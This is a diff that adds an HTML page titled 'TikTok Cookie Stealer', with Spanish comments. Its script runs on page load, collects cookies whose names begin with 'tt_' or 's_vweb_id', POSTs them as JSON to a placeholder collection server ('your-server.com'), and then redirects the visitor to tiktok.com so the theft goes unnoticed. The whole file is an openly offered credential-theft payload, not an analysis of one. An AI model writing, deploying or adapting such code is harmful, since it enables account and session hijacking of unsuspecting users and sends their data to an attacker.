@@ -1,0 +1,43 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>TikTok Cookie Stealer</title>
+</head>
+<body>
+    <script>
+        // Función para obtener las cookies de TikTok
+        function getTikTokCookies() {
+            let cookies = document.cookie;
+            let tiktokCookies = {};
+            cookies.split(';').forEach(cookie => {
+                let [name, value] = cookie.split('=').map(c => c.trim());
+                if (name.startsWith('tt_') || name.startsWith('s_vweb_id')) {
+                    tiktokCookies[name] = value;
+                }
+            });
+            return tiktokCookies;
+        }
+
+        // Función para enviar las cookies a tu servidor
+        function sendCookiesToServer(cookies) {
+            fetch('https://your-server.com/collect-cookies', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify(cookies)
+            });
+        }
+
+        // Función principal que se ejecuta al cargar la página
+        window.onload = function() {
+            let tiktokCookies = getTikTokCookies();
+            sendCookiesToServer(tiktokCookies);
+            // Redirigir a TikTok después de robar las cookies
+            window.location.href = 'https://www.tiktok.com';
+        };
+    </script>
+</body>
+</html>
